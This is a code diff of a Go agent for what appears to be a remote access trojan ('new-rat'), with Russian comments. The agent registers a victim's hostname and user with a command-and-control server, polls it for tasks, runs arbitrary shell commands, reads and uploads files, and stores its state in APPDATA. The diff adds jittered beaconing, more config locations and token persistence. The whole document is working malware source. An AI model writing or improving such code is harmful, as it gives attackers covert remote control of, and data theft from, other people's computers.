@@ -6,25 +6,31 @@ package agent
 import (
 	"bytes"
 	"context"
-	"crypto/rand"
+	crand "crypto/rand"
 	"encoding/base64"
 	"encoding/hex"
 	"encoding/json"
 	"errors"
 	"fmt"
 	"log"
+	"math/rand/v2"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"runtime"
 	"strings"
 	"time"
+	"unicode/utf8"
 
 	"github.com/P0leno/new-rat/agent/internal/c2"
 	"github.com/P0leno/new-rat/agent/internal/sysinfo"
 )
 
-const pollInterval = 2 * time.Second
+const (
+	pollInterval = 2 * time.Second
+	maxFileSize  = 4 << 20
+	maxShellOut  = 64 << 10
+)
 
 // Version — версия агента, заполняется при сборке (-ldflags).
 var Version = "0.1.0-dev"
@@ -42,41 +48,56 @@ type Agent struct {
 	username string
 }
 
-// LoadConfig читает JSON-конфиг рядом с exe (или из $NEWRAT_CONFIG).
+// LoadConfig ищет JSON-конфиг: $NEWRAT_CONFIG → exe-dir → %APPDATA%\newrat → %ProgramData%\newrat.
 func LoadConfig() (Config, error) {
-	path := os.Getenv("NEWRAT_CONFIG")
-	if path == "" {
-		exe, err := os.Executable()
-		if err != nil {
-			return Config{}, err
+	var paths []string
+	if p := os.Getenv("NEWRAT_CONFIG"); p != "" {
+		paths = append(paths, p)
+	} else {
+		for _, dir := range configDirs() {
+			paths = append(paths, filepath.Join(dir, "config.json"))
 		}
-		path = filepath.Join(filepath.Dir(exe), "config.json")
 	}
-	raw, err := os.ReadFile(path)
-	if err != nil {
-		return Config{}, err
+	var firstErr error
+	for _, path := range paths {
+		raw, err := os.ReadFile(path)
+		if err != nil {
+			if firstErr == nil {
+				firstErr = err
+			}
+			continue
+		}
+		var cf Config
+		if err := json.Unmarshal(raw, &cf); err != nil {
+			return Config{}, fmt.Errorf("%s: %w", path, err)
+		}
+		if cf.ServerURL == "" || cf.Secret == "" {
+			return Config{}, fmt.Errorf("%s: server_url/secret empty", path)
+		}
+		return cf, nil
 	}
-	var cf Config
-	if err := json.Unmarshal(raw, &cf); err != nil {
-		return Config{}, err
-	}
-	if cf.ServerURL == "" || cf.Secret == "" {
-		return Config{}, errors.New("config: server_url/secret empty")
-	}
-	return cf, nil
+	return Config{}, firstErr
 }
 
-// State хранится рядом с exe и переживает перезапуск.
+// State хранится рядом с exe (если пишется), иначе в %APPDATA%\newrat.
 type State struct {
-	ID string `json:"id"`
+	ID    string `json:"id"`
+	Token string `json:"token"`
 }
 
+// statePath выбирает путь: exe-dir доступен на запись, иначе APPDATA.
 func statePath() string {
-	exe, err := os.Executable()
-	if err != nil {
-		exe = "."
+	if exe, err := os.Executable(); err == nil {
+		path := filepath.Join(filepath.Dir(exe), "state.dat")
+		if err := writeFileAtomic(path+".probe", []byte(".")); err == nil {
+			_ = os.Remove(path + ".probe")
+			return path
+		}
 	}
-	return filepath.Join(filepath.Dir(exe), "state.dat")
+	if dir, err := appDataDir(); err == nil {
+		return filepath.Join(dir, "state.dat")
+	}
+	return "state.dat"
 }
 
 func loadState() (State, error) {
@@ -89,18 +110,22 @@ func loadState() (State, error) {
 }
 
 func saveState(s State) error {
-	raw, _ := json.Marshal(s)
-	return os.WriteFile(statePath(), raw, 0600)
+	raw, err := json.Marshal(s)
+	if err != nil {
+		return err
+	}
+	return writeFileAtomic(statePath(), raw)
 }
 
 func newID() string {
 	b := make([]byte, 8)
-	_, _ = rand.Read(b)
+	_, _ = crand.Read(b)
 	return hex.EncodeToString(b)
 }
 
 // Run — точка входа агента.
 func Run() error {
+	setupLogFile()
 	cf, err := LoadConfig()
 	if err != nil {
 		return fmt.Errorf("config: %w", err)
@@ -110,9 +135,7 @@ func Run() error {
 	st, err := loadState()
 	if err == nil && st.ID != "" {
 		a.id = st.ID
-	} else {
-		a.id = newID()
-		_ = saveState(State{ID: a.id})
+		a.client.SetKey(st.Token)
 	}
 
 	backoff := 2 * time.Second
@@ -123,14 +146,24 @@ func Run() error {
 		} else {
 			log.Printf("c2: %v (retry in %s)", err, backoff)
 		}
-		time.Sleep(backoff)
+		time.Sleep(jitter(backoff))
 		if backoff < time.Minute {
 			backoff *= 2
 		}
 	}
 }
 
+// jitter — ±30% от d.
+func jitter(d time.Duration) time.Duration {
+	delta := int64(d) * 3 / 10
+	if delta == 0 {
+		return d
+	}
+	return d + time.Duration(rand.Int64N(2*delta)-delta)
+}
+
 func (a *Agent) register() error {
+	oldID, oldToken := a.id, a.client.Key()
 	info := map[string]any{
 		"id":       a.id,
 		"hostname": a.hostname,
@@ -139,8 +172,19 @@ func (a *Agent) register() error {
 		"version":  Version,
 		"pid":      os.Getpid(),
 	}
-	body, _ := json.Marshal(info)
-	return a.client.PostJSON("/api/register", body, nil)
+	id, token, err := a.client.Register(info)
+	if err != nil {
+		return err
+	}
+	a.id = id
+	a.client.SetKey(token)
+	// state сохраняем только после успешной регистрации
+	if id != oldID || token != oldToken {
+		if err := saveState(State{ID: id, Token: token}); err != nil {
+			log.Printf("state: %v", err)
+		}
+	}
+	return nil
 }
 
 func (a *Agent) session() error {
@@ -163,6 +207,16 @@ func (a *Agent) session() error {
 }
 
 func (a *Agent) handle(t *c2.Task) {
+	defer func() {
+		if r := recover(); r != nil {
+			log.Printf("panic on %s: %v", t.Cmd, r)
+			rerr := a.client.PostResult(a.id, c2.Result{TaskID: t.ID, Error: fmt.Sprintf("panic: %v", r)})
+			if rerr != nil {
+				log.Printf("result %s: %v", t.ID, rerr)
+			}
+		}
+	}()
+
 	ctx, cancel := context.WithTimeout(context.Background(), 10*time.Minute)
 	defer cancel()
 
@@ -201,7 +255,7 @@ func (a *Agent) handle(t *c2.Task) {
 	} else {
 		res.Output = payload
 	}
-	if err := a.client.PostResult(res); err != nil {
+	if err := a.client.PostResult(a.id, res); err != nil {
 		log.Printf("result %s: %v", t.ID, err)
 	}
 }
@@ -216,11 +270,28 @@ func runShell(ctx context.Context, command string) (string, error) {
 	cmd.Stdout = &buf
 	cmd.Stderr = &buf
 	err := cmd.Run()
-	out := buf.String()
-	if len(out) > 64<<10 {
-		out = out[len(out)-64<<10:]
+	out := tailUTF8(buf.String(), maxShellOut)
+	if err != nil {
+		var ee *exec.ExitError
+		if errors.As(err, &ee) {
+			// вывод не теряем: он содержит причину, оператор увидит и код, и текст
+			return out, fmt.Errorf("exit %d: %s", ee.ExitCode(), tailUTF8(out, 1500))
+		}
+		return out, err
 	}
-	return out, err
+	return out, nil
+}
+
+// tailUTF8 обрезает строку с конца по границе руны.
+func tailUTF8(s string, limit int) string {
+	if len(s) <= limit {
+		return s
+	}
+	s = s[len(s)-limit:]
+	for len(s) > 0 && !utf8.RuneStart(s[0]) {
+		s = s[1:]
+	}
+	return s
 }
 
 func listDir(dir string) ([]map[string]any, error) {
@@ -247,20 +318,31 @@ func parseUpload(args json.RawMessage) (string, []byte, error) {
 	if err := json.Unmarshal(args, &pair); err != nil || len(pair) < 2 {
 		return "", nil, errors.New("upload: expected [filename, base64]")
 	}
+	name := filepath.Base(strings.TrimSpace(strings.ReplaceAll(pair[0], `\`, "/")))
+	if name == "" || name == "." {
+		return "", nil, errors.New("upload: empty filename")
+	}
 	data, err := base64.StdEncoding.DecodeString(strings.TrimSpace(pair[1]))
 	if err != nil {
 		return "", nil, fmt.Errorf("upload: bad base64: %w", err)
 	}
-	return pair[0], data, nil
+	return name, data, nil
 }
 
 func readFile(path string) (map[string]any, error) {
-	data, err := os.ReadFile(path)
+	fi, err := os.Stat(path)
 	if err != nil {
 		return nil, err
 	}
-	if len(data) > 4<<20 {
-		return nil, fmt.Errorf("file too big: %d bytes (limit 4 MiB)", len(data))
+	if fi.IsDir() {
+		return nil, fmt.Errorf("%s is a directory", path)
+	}
+	if fi.Size() > maxFileSize {
+		return nil, fmt.Errorf("file too big: %d bytes (limit 4 MiB)", fi.Size())
+	}
+	data, err := os.ReadFile(path)
+	if err != nil {
+		return nil, err
 	}
 	return map[string]any{
 		"name": filepath.Base(path),
